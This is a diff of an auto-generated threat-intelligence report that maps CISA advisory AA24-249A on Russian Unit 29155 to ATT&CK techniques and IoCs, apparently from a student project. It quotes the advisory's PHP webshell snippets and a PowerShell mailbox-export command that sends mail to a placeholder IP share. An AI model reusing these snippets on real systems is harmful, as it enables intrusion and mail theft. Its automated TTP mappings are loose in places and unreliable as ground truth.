@@ -183,13 +183,13 @@
   <header>
     <div>
       <h1>CTI-Verify Report: AA24-249A_russian_military</h1>
-      <p class="subtitle">Source: C:\Users\Lysander\Downloads\Stage1_GroupO_ExplainableHybridCTI-v3\05_Data_or_Sample_Input\advisories\AA24-249A_russian_military.txt | Verifier: attack_bert | Generated: 2027-01-01 12:25:11 UTC</p>
+      <p class="subtitle">Source: C:\Users\Lysander\Downloads\Stage1_GroupO_ExplainableHybridCTI-v3\05_Data_or_Sample_Input\advisories\AA24-249A_russian_military.txt | Verifier: attack_bert | Generated: 2027-01-01 13:58:32 UTC</p>
       <span class="badge">PRELIMINARY PROOF-OF-CONCEPT / EXPECTED OUTPUT — IDB30102 GROUP O</span>
     </div>
     <div class="summary-badge">
       <div><strong>STIX 2.1:</strong> 0 schema errors</div>
       <div><strong>Grounding:</strong> 100.0% span-verified</div>
-      <div><strong>Mode C Runtime:</strong> 11.91s (Offline CPU)</div>
+      <div><strong>Mode C Runtime:</strong> 12.03s (Offline CPU)</div>
     </div>
   </header>
 
@@ -207,8 +207,8 @@
       </div>
       <div class="kpi">
         <div class="label">Verified ATT&amp;CK TTPs</div>
-        <div class="value">40</div>
-        <div class="sub">231 flagged for review</div>
+        <div class="value">46</div>
+        <div class="sub">53 flagged for review</div>
       </div>
       <div class="kpi">
         <div class="label">STIX 2.1 Validation</div>
@@ -222,7 +222,7 @@
       </div>
       <div class="kpi">
         <div class="label">Processing Runtime</div>
-        <div class="value">11.91s</div>
+        <div class="value">12.03s</div>
         <div class="sub">Offline CPU-only (Mode C)</div>
       </div>
     </div>
@@ -235,7 +235,7 @@
             <i class="swatch ioc"></i> Verified IoCs (226)
           </button>
           <button type="button" class="toggle-btn active" data-toggle="ttp" onclick="toggleHighlight('ttp', this)">
-            <i class="swatch ttp"></i> Verified TTPs (40)
+            <i class="swatch ttp"></i> Verified TTPs (46)
           </button>
           <button type="button" class="toggle-btn active" data-toggle="benign" onclick="toggleHighlight('benign', this)">
             <i class="swatch benign"></i> Benign Filtered (11)
@@ -379,7 +379,7 @@ Additional observations were collected from victim engagement and analysis, incl
 Encrypted Communication
 Once Unit 29155 cyber actors gain access to the victims’ internal network, the victims have observed:
 <mark class="hl-ttp" title="T1071.004 DNS (conf=0.98) — Explicit ATT&amp;CK ID anchor (T1071.004) cited in source text.">- Using Domain Name System (DNS) tunneling tools, such as dnscat/2 and Iodine, to tunnel IPv4 network traffic [ T1071.004 ].</mark> For example, Iodine was used to tunnel data via <mark class="hl-ioc" title="Verified DOMAIN: dns.test658324901domain.me (conf=1.00)">dns.test658324901domain.me</mark> .
-- Configuring a proxy within the victim infrastructure and executing commands within the network via ProxyChains. <mark class="hl-ttp" title="T1090.003 Multi-hop Proxy (conf=0.98) — Explicit ATT&amp;CK ID anchor (T1090.003) cited in source text. | T1090 Proxy (conf=0.87) — Stage 2A/2B ATTACK_BERT match (BM25=0.79, cos=0.88, conf=0.87 &gt;= 0.82).">ProxyChains—a tool used to route internal traffic through a series of proxies [ T1090.003 ]—has been used to provide further anonymity and modify system configuration to force network traffic through chains of SOCKS5 proxies and respective ports.</mark> The following ports used by actor infrastructure include:
+- Configuring a proxy within the victim infrastructure and executing commands within the network via ProxyChains. <mark class="hl-ttp" title="T1090.003 Multi-hop Proxy (conf=0.98) — Explicit ATT&amp;CK ID anchor (T1090.003) cited in source text. | T1090 Proxy (conf=0.96) — Stage 2A/2B ATTACK_BERT match (BM25=0.79, cos=0.88, conf=0.96 &gt;= 0.82).">ProxyChains—a tool used to route internal traffic through a series of proxies [ T1090.003 ]—has been used to provide further anonymity and modify system configuration to force network traffic through chains of SOCKS5 proxies and respective ports.</mark> The following ports used by actor infrastructure include:
 - 1080
 - 1333
 - 13381
@@ -402,15 +402,15 @@ usr/local/www/apache24/data/-redacted-/plugins/extension/oomla/oomla.php | if (i
 Usr/local/www/apache24/data/-redacted-/plugins/authentication/joomla/oomla.php | function nb_res($a) { eval(system(&#x27;base64 decode ($a) &#x27;); } | Allows program to run.
 Usr/local/www/apache24/data/-redacted-/plugins/privacy/contact/contact.php | if (isset($_POST[&#x27;fl&#x27;])) { $fl=$_POST[&#x27;fl&#x27;] ; $f2=$_POST[&#x27;f2&#x27;] ; $content = base64 decode($fl); $h = fopen($f2.&quot;w&quot;); $text = &quot;$content&quot;; fwrite($h.$text) ; fclose ($h) ; } | Allows writing to files.
 Exfiltration
-<mark class="hl-ttp" title="T1560 Archive Collected Data (conf=0.98) — Explicit ATT&amp;CK ID anchor (T1560) cited in source text.">In several instances, analysis identified Unit 29155 cyber actors compressing victim data [ T1560 ] (e.g., the entire filesystem, select file system artifacts or user data, and/or database dumps) to send back to their infrastructure.</mark> These cyber actors commonly use the command-line program Rclone to exfiltrate data to a remote location from victim infrastructure.
+<mark class="hl-ttp" title="T1560 Archive Collected Data (conf=0.98) — Explicit ATT&amp;CK ID anchor (T1560) cited in source text.">In several instances, analysis identified Unit 29155 cyber actors compressing victim data [ T1560 ] (e.g., the entire filesystem, select file system artifacts or user data, and/or database dumps) to send back to their infrastructure.</mark> <mark class="hl-ttp" title="T1048.002 Exfiltration Over Asymmetric Encrypted Non-C2 Protocol (conf=0.88) — Stage 2A/2B ATTACK_BERT match (BM25=0.19, cos=0.88, conf=0.88 &gt;= 0.82). | T1048.003 Exfiltration Over Unencrypted Non-C2 Protocol (conf=0.86) — Stage 2A/2B ATTACK_BERT match (BM25=0.22, cos=0.86, conf=0.86 &gt;= 0.82).">These cyber actors commonly use the command-line program Rclone to exfiltrate data to a remote location from victim infrastructure.</mark>
 <mark class="hl-ttp" title="T1003.001 LSASS Memory (conf=0.98) — Explicit ATT&amp;CK ID anchor (T1003.001) cited in source text. | T1003.002 Security Account Manager (conf=0.98) — Explicit ATT&amp;CK ID anchor (T1003.002) cited in source text. | T1654 Log Enumeration (conf=0.98) — Explicit ATT&amp;CK ID anchor (T1654) cited in source text.">Unit 29155 cyber actors have exfiltrated Windows processes and artifacts, such as Local Security Authority Subsystem Service (LSASS) memory dumps [ T1003.001 ], Security Accounts Manager (SAM) files [ T1003.002 ], and SECURITY and SYSTEM event log files [ T1654 ].</mark> <mark class="hl-ttp" title="T1059.001 PowerShell (conf=0.98) — Explicit ATT&amp;CK ID anchor (T1059.001) cited in source text. | T1114 Email Collection (conf=0.98) — Explicit ATT&amp;CK ID anchor (T1114) cited in source text.">As seen in victim incident response results, actor infrastructure has also been used to compromise multiple mail servers [ T1114 ] and exfiltrate mail artifacts, such as email messages, using PowerShell [ T1059.001 ] via the following command:</mark>
 powershell New-MailboxExportRequest – Mailbox &lt;resource&gt; – FilePath `\\{IP Address}\sharefolder\1.pst`
 MITRE ATT&amp;CK Tactics and Techniques
 See Table 3 to Table 14 for all referenced threat actor tactics and techniques in this advisory. For assistance with mapping malicious cyber activity to the MITRE ATT&amp;CK framework, see CISA and MITRE ATT&amp;CK’s Best Practices for MITRE ATT&amp;CK Mapping and CISA’s Decider Tool .
 Technique Title | ID | Use
 <mark class="hl-ttp" title="T1596.001 DNS/Passive DNS (conf=0.90) — Stage 2A/2B ATTACK_BERT match (BM25=0.79, cos=0.92, conf=0.90 &gt;= 0.82).">Gather Victim Network Information: DNS | T1590.002 | Unit 29155 cyber actors have used Amass and VirusTotal to obtain information about victims’ DNS for possible use during targeting, such as subdomains for target websites.</mark>
-Active Scanning | T1595 | Unit 29155 cyber actors use publicly available tools to gather information for possible use during targeting.
-<mark class="hl-ttp" title="T1590.005 IP Addresses (conf=0.82) — Stage 2A/2B ATTACK_BERT match (BM25=0.74, cos=0.84, conf=0.82 &gt;= 0.82).">Active Scanning: Scanning IP Blocks | T1595.001 | Unit 29155 cyber actors use various open source scanning tools to scan for victim IP ranges.</mark>
+<mark class="hl-ttp" title="T1681 Search Threat Vendor Data (conf=0.83) — Stage 2A/2B ATTACK_BERT match (BM25=0.08, cos=0.86, conf=0.83 &gt;= 0.82).">Active Scanning | T1595 | Unit 29155 cyber actors use publicly available tools to gather information for possible use during targeting.</mark>
+<mark class="hl-ttp" title="T1590.005 IP Addresses (conf=0.85) — Stage 2A/2B ATTACK_BERT match (BM25=0.74, cos=0.84, conf=0.85 &gt;= 0.82).">Active Scanning: Scanning IP Blocks | T1595.001 | Unit 29155 cyber actors use various open source scanning tools to scan for victim IP ranges.</mark>
 Active Scanning: Vulnerability Scanning | T1595.002 | Unit 29155 cyber actors use publicly available scanning tools to enable their discovery of IoT devices and exploitable vulnerabilities. Tools leveraged for scanning include Acunetix, Amass, Droopescan, eScan, and JoomScan.
 Search Open Technical Databases: Scan Databases | T1596.005 | Unit 29155 cyber actors use publicly available platforms like Shodan to identify internet connected hosts.
 Technique Title | ID | Use
@@ -438,16 +438,16 @@ Technique Title | ID | Use
 Email Collection | T1114 | Unit 29155 cyber actors have used their infrastructure to compromise multiple victims’ mail servers and exfiltrate mail artifacts, such as email messages.
 Video Capture | T1125 | Unit 29155 cyber actors have exploited IoT devices, specifically IP cameras with default usernames and passwords, and exfiltrated images.
 <mark class="hl-ttp" title="T1213.001 Confluence (conf=0.98) — Explicit ATT&amp;CK ID anchor (T1213.001) cited in source text.">Data from Information Repositories: Confluence | T1213.001 | Unit 29155 cyber actors leveraged Through the Wire against the victim’s internet-facing Confluence server.</mark>
-<mark class="hl-ttp" title="T1560.001 Archive via Utility (conf=0.85) — Stage 2A/2B ATTACK_BERT match (BM25=0.68, cos=0.88, conf=0.85 &gt;= 0.82). | T1560.002 Archive via Library (conf=0.84) — Stage 2A/2B ATTACK_BERT match (BM25=0.71, cos=0.87, conf=0.84 &gt;= 0.82).">Archive Collected Data | T1560 | Unit 29155 cyber actors compress victim data (e.g., the entire filesystem, select file system artifacts or user data, and/or database dumps) to send back to their infrastructure.</mark>
+<mark class="hl-ttp" title="T1560.001 Archive via Utility (conf=0.91) — Stage 2A/2B ATTACK_BERT match (BM25=0.68, cos=0.88, conf=0.91 &gt;= 0.82). | T1560.002 Archive via Library (conf=0.90) — Stage 2A/2B ATTACK_BERT match (BM25=0.71, cos=0.87, conf=0.90 &gt;= 0.82).">Archive Collected Data | T1560 | Unit 29155 cyber actors compress victim data (e.g., the entire filesystem, select file system artifacts or user data, and/or database dumps) to send back to their infrastructure.</mark>
 Technique Title | ID | Use
-<mark class="hl-ttp" title="T1090.002 External Proxy (conf=0.86) — Stage 2A/2B ATTACK_BERT match (BM25=0.49, cos=0.93, conf=0.86 &gt;= 0.82). | T1090.001 Internal Proxy (conf=0.86) — Stage 2A/2B ATTACK_BERT match (BM25=0.52, cos=0.92, conf=0.86 &gt;= 0.82).">Proxy: Multi-hop Proxy | T1090.003 | Unit 29155 cyber actors executed commands via ProxyChains—a tool used to route internal traffic through a series of proxies.</mark> ProxyChains was also used to provide further anonymity and modify system configuration to force network traffic through chains of SOCKS5 proxies and respective ports.
+<mark class="hl-ttp" title="T1090.002 External Proxy (conf=0.95) — Stage 2A/2B ATTACK_BERT match (BM25=0.49, cos=0.93, conf=0.95 &gt;= 0.82).">Proxy: Multi-hop Proxy | T1090.003 | Unit 29155 cyber actors executed commands via ProxyChains—a tool used to route internal traffic through a series of proxies.</mark> ProxyChains was also used to provide further anonymity and modify system configuration to force network traffic through chains of SOCKS5 proxies and respective ports.
 Application Layer Protocol: Web Protocols | T1071.001 | Unit 29155 cyber actors use POST requests over HTTP to send payloads to victims.
 Application Layer Protocol: DNS | T1071.004 | Unit 29155 cyber actors used DNS tunneling tools, such as dnscat/2 and Iodine, to tunnel IPv4 network traffic.
-Non-Application Layer Protocol | T1095 | Unit 29155 cyber actors commonly use a reverse TCP connection to initiate communication with their infrastructure.
+<mark class="hl-ttp" title="T1071 Application Layer Protocol (conf=0.87) — Stage 2A/2B ATTACK_BERT match (BM25=0.41, cos=0.84, conf=0.87 &gt;= 0.82).">Non-Application Layer Protocol | T1095 | Unit 29155 cyber actors commonly use a reverse TCP connection to initiate communication with their infrastructure.</mark>
 Ingress Tool Transfer | T1105 | When an exploit is successfully executed on a victim system, Unit 29155 cyber actors are known to launch the Meterpreter payload to initiate communication with their actor-controlled systems.
 Protocol Tunneling | T1572 | Unit 29155 cyber actors have used infrastructure configured with OpenVPN configuration to tunnel traffic over a single port (1194), VPNs, and GOST to anonymize their operational activity.
 Technique Title | ID | Use
-Exfiltration Over Web Service: Exfiltration to Cloud Storage | T1567.002 | Unit 29155 cyber actors exfiltrated data to the cloud storage and file hosting service, MEGA (mega[.]nz), using Rclone.
+<mark class="hl-ttp" title="T1567 Exfiltration Over Web Service (conf=0.82) — Stage 2A/2B ATTACK_BERT match (BM25=0.61, cos=0.82, conf=0.82 &gt;= 0.82).">Exfiltration Over Web Service: Exfiltration to Cloud Storage | T1567.002 | Unit 29155 cyber actors exfiltrated data to the cloud storage and file hosting service, MEGA (mega[.]nz), using Rclone.</mark>
 Technique Title | ID | Use
 Data Destruction | T1485 | Unit 29155 cyber actors’ objectives include the destruction of data.
 Mitigations
@@ -611,7 +611,7 @@ Linker | Microsoft Linker(6.0)[DLL32]
 TimeDateStamp | 2022-01-10 09:39:31
 The original filename from the resulting payload was a Dynamic Link Library (DLL) file, Frkmlkdkdubkznbkmcf.dll ; its attributes are listed in Table 21 :
 Resources | Classes | Methods
-\u2005 \u2005 \u2009 \u2008 \u2001 \u2007 \u2009 \u200b \u200a \u2005 Note: This format annotates action taken by EazFuscator to obfuscate items, making it difficult for malware analysts to review. | Main - ClassLibrary1 | \u0002
+<mark class="hl-ttp" title="T1027 Obfuscated Files or Information (conf=0.84) — Stage 2A/2B ATTACK_BERT match (BM25=0.23, cos=0.84, conf=0.84 &gt;= 0.82). | T1140 Deobfuscate/Decode Files or Information (conf=0.83) — Stage 2A/2B ATTACK_BERT match (BM25=0.13, cos=0.85, conf=0.83 &gt;= 0.82).">\u2005 \u2005 \u2009 \u2008 \u2001 \u2007 \u2009 \u200b \u200a \u2005 Note: This format annotates action taken by EazFuscator to obfuscate items, making it difficult for malware analysts to review. | Main - ClassLibrary1 | \u0002</mark>
 <mark class="hl-ioc" title="Verified MD5: 7c8cb5598e724d34384cce7402b11f0e (conf=1.00)">7c8cb5598e724d34384cce7402b11f0e</mark> | pc1eOx2WJVV1579235895 – | Ylfwdwgmpilzyaph
 <mark class="hl-ioc" title="Verified MD5: 78c855a088924e92a7f60d661c3d1845 (conf=1.00)">78c855a088924e92a7f60d661c3d1845</mark>
 stage2.exe was observed calling method Ylfwdwgmpilzyaph to begin decrypting resource 78c855a088924e92a7f60d661c3d1845 . The reflection library was used to execute method Ylfwdwgmpilzyaph , as shown in the following C# code block:
@@ -2865,7 +2865,7 @@ A Tale of Two SOCs: Insights From Two Red Team Assessments
     </section>
 
     <section class="card">
-      <h2>3. Verified MITRE ATT&amp;CK Techniques (40)</h2>
+      <h2>3. Verified MITRE ATT&amp;CK Techniques (46)</h2>
       
       <table>
         <thead>
@@ -3169,6 +3169,42 @@ A Tale of Two SOCs: Insights From Two Red Team Assessments
           </tr>
           
           <tr>
+            <td><span class="pill ttp">T1090</span></td>
+            <td>Proxy</td>
+            <td>Command And Control</td>
+            <td>0.956</td>
+            <td><code>[17998, 18244]</code></td>
+            <td class="snippet"><strong>Stage 2A/2B ATTACK_BERT match (BM25=0.79, cos=0.88, conf=0.96 &gt;= 0.82).</strong><br/>ProxyChains—a tool used to route internal traffic through a series of proxies [ T1090.003 ]—has been used to provide further anonymity and modify system configuration to force network traffic through ...</td>
+          </tr>
+          
+          <tr>
+            <td><span class="pill ttp">T1090.002</span></td>
+            <td>External Proxy</td>
+            <td>Command And Control</td>
+            <td>0.951</td>
+            <td><code>[25749, 25910]</code></td>
+            <td class="snippet"><strong>Stage 2A/2B ATTACK_BERT match (BM25=0.49, cos=0.93, conf=0.95 &gt;= 0.82).</strong><br/>Proxy: Multi-hop Proxy | T1090.003 | Unit 29155 cyber actors executed commands via ProxyChains—a tool used to route internal traffic through a series of proxies.</td>
+          </tr>
+          
+          <tr>
+            <td><span class="pill ttp">T1560.001</span></td>
+            <td>Archive via Utility</td>
+            <td>Collection</td>
+            <td>0.912</td>
+            <td><code>[25510, 25721]</code></td>
+            <td class="snippet"><strong>Stage 2A/2B ATTACK_BERT match (BM25=0.68, cos=0.88, conf=0.91 &gt;= 0.82).</strong><br/>Archive Collected Data | T1560 | Unit 29155 cyber actors compress victim data (e.g., the entire filesystem, select file system artifacts or user data, and/or database dumps) to send back to their infr...</td>
+          </tr>
+          
+          <tr>
+            <td><span class="pill ttp">T1560.002</span></td>
+            <td>Archive via Library</td>
+            <td>Collection</td>
+            <td>0.903</td>
+            <td><code>[25510, 25721]</code></td>
+            <td class="snippet"><strong>Stage 2A/2B ATTACK_BERT match (BM25=0.71, cos=0.87, conf=0.90 &gt;= 0.82).</strong><br/>Archive Collected Data | T1560 | Unit 29155 cyber actors compress victim data (e.g., the entire filesystem, select file system artifacts or user data, and/or database dumps) to send back to their infr...</td>
+          </tr>
+          
+          <tr>
             <td><span class="pill ttp">T1596.001</span></td>
             <td>DNS/Passive DNS</td>
             <td>Reconnaissance</td>
@@ -3178,48 +3214,48 @@ A Tale of Two SOCs: Insights From Two Red Team Assessments
           </tr>
           
           <tr>
-            <td><span class="pill ttp">T1090</span></td>
-            <td>Proxy</td>
+            <td><span class="pill ttp">T1048.002</span></td>
+            <td>Exfiltration Over Asymmetric Encrypted Non-C2 Protocol</td>
+            <td>Exfiltration</td>
+            <td>0.879</td>
+            <td><code>[20194, 20325]</code></td>
+            <td class="snippet"><strong>Stage 2A/2B ATTACK_BERT match (BM25=0.19, cos=0.88, conf=0.88 &gt;= 0.82).</strong><br/>These cyber actors commonly use the command-line program Rclone to exfiltrate data to a remote location from victim infrastructure.</td>
+          </tr>
+          
+          <tr>
+            <td><span class="pill ttp">T1071</span></td>
+            <td>Application Layer Protocol</td>
             <td>Command And Control</td>
             <td>0.866</td>
-            <td><code>[17998, 18244]</code></td>
-            <td class="snippet"><strong>Stage 2A/2B ATTACK_BERT match (BM25=0.79, cos=0.88, conf=0.87 &gt;= 0.82).</strong><br/>ProxyChains—a tool used to route internal traffic through a series of proxies [ T1090.003 ]—has been used to provide further anonymity and modify system configuration to force network traffic through ...</td>
+            <td><code>[26372, 26527]</code></td>
+            <td class="snippet"><strong>Stage 2A/2B ATTACK_BERT match (BM25=0.41, cos=0.84, conf=0.87 &gt;= 0.82).</strong><br/>Non-Application Layer Protocol | T1095 | Unit 29155 cyber actors commonly use a reverse TCP connection to initiate communication with their infrastructure.</td>
           </tr>
           
           <tr>
-            <td><span class="pill ttp">T1090.002</span></td>
-            <td>External Proxy</td>
-            <td>Command And Control</td>
-            <td>0.861</td>
-            <td><code>[25749, 25910]</code></td>
-            <td class="snippet"><strong>Stage 2A/2B ATTACK_BERT match (BM25=0.49, cos=0.93, conf=0.86 &gt;= 0.82).</strong><br/>Proxy: Multi-hop Proxy | T1090.003 | Unit 29155 cyber actors executed commands via ProxyChains—a tool used to route internal traffic through a series of proxies.</td>
+            <td><span class="pill ttp">T1048.003</span></td>
+            <td>Exfiltration Over Unencrypted Non-C2 Protocol</td>
+            <td>Exfiltration</td>
+            <td>0.863</td>
+            <td><code>[20194, 20325]</code></td>
+            <td class="snippet"><strong>Stage 2A/2B ATTACK_BERT match (BM25=0.22, cos=0.86, conf=0.86 &gt;= 0.82).</strong><br/>These cyber actors commonly use the command-line program Rclone to exfiltrate data to a remote location from victim infrastructure.</td>
           </tr>
           
           <tr>
-            <td><span class="pill ttp">T1090.001</span></td>
-            <td>Internal Proxy</td>
-            <td>Command And Control</td>
-            <td>0.857</td>
-            <td><code>[25749, 25910]</code></td>
-            <td class="snippet"><strong>Stage 2A/2B ATTACK_BERT match (BM25=0.52, cos=0.92, conf=0.86 &gt;= 0.82).</strong><br/>Proxy: Multi-hop Proxy | T1090.003 | Unit 29155 cyber actors executed commands via ProxyChains—a tool used to route internal traffic through a series of proxies.</td>
+            <td><span class="pill ttp">T1590.005</span></td>
+            <td>IP Addresses</td>
+            <td>Reconnaissance</td>
+            <td>0.853</td>
+            <td><code>[21636, 21778]</code></td>
+            <td class="snippet"><strong>Stage 2A/2B ATTACK_BERT match (BM25=0.74, cos=0.84, conf=0.85 &gt;= 0.82).</strong><br/>Active Scanning: Scanning IP Blocks | T1595.001 | Unit 29155 cyber actors use various open source scanning tools to scan for victim IP ranges.</td>
           </tr>
           
           <tr>
-            <td><span class="pill ttp">T1560.001</span></td>
-            <td>Archive via Utility</td>
-            <td>Collection</td>
-            <td>0.852</td>
-            <td><code>[25510, 25721]</code></td>
-            <td class="snippet"><strong>Stage 2A/2B ATTACK_BERT match (BM25=0.68, cos=0.88, conf=0.85 &gt;= 0.82).</strong><br/>Archive Collected Data | T1560 | Unit 29155 cyber actors compress victim data (e.g., the entire filesystem, select file system artifacts or user data, and/or database dumps) to send back to their infr...</td>
-          </tr>
-          
-          <tr>
-            <td><span class="pill ttp">T1560.002</span></td>
-            <td>Archive via Library</td>
-            <td>Collection</td>
-            <td>0.843</td>
-            <td><code>[25510, 25721]</code></td>
-            <td class="snippet"><strong>Stage 2A/2B ATTACK_BERT match (BM25=0.71, cos=0.87, conf=0.84 &gt;= 0.82).</strong><br/>Archive Collected Data | T1560 | Unit 29155 cyber actors compress victim data (e.g., the entire filesystem, select file system artifacts or user data, and/or database dumps) to send back to their infr...</td>
+            <td><span class="pill ttp">T1027</span></td>
+            <td>Obfuscated Files or Information</td>
+            <td>Stealth</td>
+            <td>0.839</td>
+            <td><code>[46167, 46396]</code></td>
+            <td class="snippet"><strong>Stage 2A/2B ATTACK_BERT match (BM25=0.23, cos=0.84, conf=0.84 &gt;= 0.82).</strong><br/>\u2005 \u2005 \u2009 \u2008 \u2001 \u2007 \u2009 \u200b \u200a \u2005 Note: This format annotates action taken by EazFuscator to obfuscate items, making it difficult for malware analysts to review. | ...</td>
           </tr>
           
           <tr>
@@ -3232,12 +3268,30 @@ A Tale of Two SOCs: Insights From Two Red Team Assessments
           </tr>
           
           <tr>
-            <td><span class="pill ttp">T1590.005</span></td>
-            <td>IP Addresses</td>
+            <td><span class="pill ttp">T1681</span></td>
+            <td>Search Threat Vendor Data</td>
             <td>Reconnaissance</td>
+            <td>0.834</td>
+            <td><code>[21500, 21635]</code></td>
+            <td class="snippet"><strong>Stage 2A/2B ATTACK_BERT match (BM25=0.08, cos=0.86, conf=0.83 &gt;= 0.82).</strong><br/>Active Scanning | T1595 | Unit 29155 cyber actors use publicly available tools to gather information for possible use during targeting.</td>
+          </tr>
+          
+          <tr>
+            <td><span class="pill ttp">T1140</span></td>
+            <td>Deobfuscate/Decode Files or Information</td>
+            <td>Stealth</td>
+            <td>0.830</td>
+            <td><code>[46167, 46396]</code></td>
+            <td class="snippet"><strong>Stage 2A/2B ATTACK_BERT match (BM25=0.13, cos=0.85, conf=0.83 &gt;= 0.82).</strong><br/>\u2005 \u2005 \u2009 \u2008 \u2001 \u2007 \u2009 \u200b \u200a \u2005 Note: This format annotates action taken by EazFuscator to obfuscate items, making it difficult for malware analysts to review. | ...</td>
+          </tr>
+          
+          <tr>
+            <td><span class="pill ttp">T1567</span></td>
+            <td>Exfiltration Over Web Service</td>
+            <td>Exfiltration</td>
             <td>0.823</td>
-            <td><code>[21636, 21778]</code></td>
-            <td class="snippet"><strong>Stage 2A/2B ATTACK_BERT match (BM25=0.74, cos=0.84, conf=0.82 &gt;= 0.82).</strong><br/>Active Scanning: Scanning IP Blocks | T1595.001 | Unit 29155 cyber actors use various open source scanning tools to scan for victim IP ranges.</td>
+            <td><code>[26996, 27190]</code></td>
+            <td class="snippet"><strong>Stage 2A/2B ATTACK_BERT match (BM25=0.61, cos=0.82, conf=0.82 &gt;= 0.82).</strong><br/>Exfiltration Over Web Service: Exfiltration to Cloud Storage | T1567.002 | Unit 29155 cyber actors exfiltrated data to the cloud storage and file hosting service, MEGA (mega[.]nz), using Rclone.</td>
           </tr>
           
         </tbody>
@@ -3342,16 +3396,16 @@ A Tale of Two SOCs: Insights From Two Red Team Assessments
     </section>
 
     <section class="card">
-      <h2>5. Needs Analyst Review — Flagged TTP Candidates (231)</h2>
+      <h2>5. Needs Analyst Review — Flagged TTP Candidates (53)</h2>
       
       <details id="review-details" open>
-        <summary>Toggle Flagged TTP Candidates (showing top 25 of 231 by default)</summary>
+        <summary>Toggle Flagged TTP Candidates (showing top 25 of 53 by default)</summary>
         <div class="toolbar" style="margin-top:10px;">
           <input id="review-search" class="search-input" type="text" placeholder="Filter by T-ID, name, tactic, or reason..." oninput="filterReviewRows()" />
           <div>
             <span id="review-count" style="font-size:0.82rem;color:var(--muted);margin-right:10px;"></span>
             
-            <button id="expand-btn" type="button" class="btn secondary" onclick="toggleExpandAll()">Expand All (231)</button>
+            <button id="expand-btn" type="button" class="btn secondary" onclick="toggleExpandAll()">Expand All (53)</button>
             
           </div>
         </div>
@@ -3367,12 +3421,52 @@ A Tale of Two SOCs: Insights From Two Red Team Assessments
           </thead>
           <tbody>
             
-            <tr class="review-row " data-search="t1048.002 exfiltration over asymmetric encrypted non-c2 protocol exfiltration below threshold (combined=0.82 &lt; 0.82; bm25=0.19, cos=0.88) — flagged for analyst review.">
-              <td><span class="pill review">T1048.002</span></td>
-              <td>Exfiltration Over Asymmetric Encrypted Non-C2 Protocol</td>
-              <td>Exfiltration</td>
-              <td>0.819</td>
-              <td class="snippet">Below threshold (combined=0.82 &lt; 0.82; BM25=0.19, cos=0.88) — flagged for analyst review.</td>
+            <tr class="review-row " data-search="t1110.001 password guessing credential access below cosine floor (cos=0.81 &lt; 0.82; combined=0.85, bm25=0.69) — flagged for analyst review.">
+              <td><span class="pill review">T1110.001</span></td>
+              <td>Password Guessing</td>
+              <td>Credential Access</td>
+              <td>0.850</td>
+              <td class="snippet">Below cosine floor (cos=0.81 &lt; 0.82; combined=0.85, BM25=0.69) — flagged for analyst review.</td>
+            </tr>
+            
+            <tr class="review-row " data-search="t1003.003 ntds credential access below cosine floor (cos=0.79 &lt; 0.82; combined=0.83, bm25=0.34) — flagged for analyst review.">
+              <td><span class="pill review">T1003.003</span></td>
+              <td>NTDS</td>
+              <td>Credential Access</td>
+              <td>0.825</td>
+              <td class="snippet">Below cosine floor (cos=0.79 &lt; 0.82; combined=0.83, BM25=0.34) — flagged for analyst review.</td>
+            </tr>
+            
+            <tr class="review-row " data-search="t1003.006 dcsync credential access below threshold (combined=0.82 &lt; 0.82; bm25=0.15, cos=0.90) — flagged for analyst review.">
+              <td><span class="pill review">T1003.006</span></td>
+              <td>DCSync</td>
+              <td>Credential Access</td>
+              <td>0.816</td>
+              <td class="snippet">Below threshold (combined=0.82 &lt; 0.82; BM25=0.15, cos=0.90) — flagged for analyst review.</td>
+            </tr>
+            
+            <tr class="review-row " data-search="t1068 exploitation for privilege escalation privilege escalation below threshold (combined=0.81 &lt; 0.82; bm25=0.14, cos=0.86) — flagged for analyst review.">
+              <td><span class="pill review">T1068</span></td>
+              <td>Exploitation for Privilege Escalation</td>
+              <td>Privilege Escalation</td>
+              <td>0.810</td>
+              <td class="snippet">Below threshold (combined=0.81 &lt; 0.82; BM25=0.14, cos=0.86) — flagged for analyst review.</td>
+            </tr>
+            
+            <tr class="review-row " data-search="t1110 brute force credential access below threshold (combined=0.81 &lt; 0.82; bm25=0.35, cos=0.85) — flagged for analyst review.">
+              <td><span class="pill review">T1110</span></td>
+              <td>Brute Force</td>
+              <td>Credential Access</td>
+              <td>0.810</td>
+              <td class="snippet">Below threshold (combined=0.81 &lt; 0.82; BM25=0.35, cos=0.85) — flagged for analyst review.</td>
+            </tr>
+            
+            <tr class="review-row " data-search="t1596 search open technical databases reconnaissance below threshold (combined=0.81 &lt; 0.82; bm25=0.14, cos=0.85) — flagged for analyst review.">
+              <td><span class="pill review">T1596</span></td>
+              <td>Search Open Technical Databases</td>
+              <td>Reconnaissance</td>
+              <td>0.807</td>
+              <td class="snippet">Below threshold (combined=0.81 &lt; 0.82; BM25=0.14, cos=0.85) — flagged for analyst review.</td>
             </tr>
             
             <tr class="review-row " data-search="t1556.006 multi-factor authentication defense impairment, persistence, credential access below threshold (combined=0.80 &lt; 0.82; bm25=0.43, cos=0.87) — flagged for analyst review.">
@@ -3383,60 +3477,36 @@ A Tale of Two SOCs: Insights From Two Red Team Assessments
               <td class="snippet">Below threshold (combined=0.80 &lt; 0.82; BM25=0.43, cos=0.87) — flagged for analyst review.</td>
             </tr>
             
-            <tr class="review-row " data-search="t1048.003 exfiltration over unencrypted non-c2 protocol exfiltration below threshold (combined=0.80 &lt; 0.82; bm25=0.22, cos=0.86) — flagged for analyst review.">
-              <td><span class="pill review">T1048.003</span></td>
-              <td>Exfiltration Over Unencrypted Non-C2 Protocol</td>
-              <td>Exfiltration</td>
-              <td>0.803</td>
-              <td class="snippet">Below threshold (combined=0.80 &lt; 0.82; BM25=0.22, cos=0.86) — flagged for analyst review.</td>
+            <tr class="review-row " data-search="t1542.003 bootkit stealth, persistence below threshold (combined=0.79 &lt; 0.82; bm25=0.80, cos=0.71) — flagged for analyst review.">
+              <td><span class="pill review">T1542.003</span></td>
+              <td>Bootkit</td>
+              <td>Stealth, Persistence</td>
+              <td>0.794</td>
+              <td class="snippet">Below threshold (combined=0.79 &lt; 0.82; BM25=0.80, cos=0.71) — flagged for analyst review.</td>
             </tr>
             
-            <tr class="review-row " data-search="t1567 exfiltration over web service exfiltration below threshold (combined=0.79 &lt; 0.82; bm25=0.61, cos=0.82) — flagged for analyst review.">
-              <td><span class="pill review">T1567</span></td>
-              <td>Exfiltration Over Web Service</td>
-              <td>Exfiltration</td>
+            <tr class="review-row " data-search="t1561.001 disk content wipe impact below threshold (combined=0.79 &lt; 0.82; bm25=0.32, cos=0.84) — flagged for analyst review.">
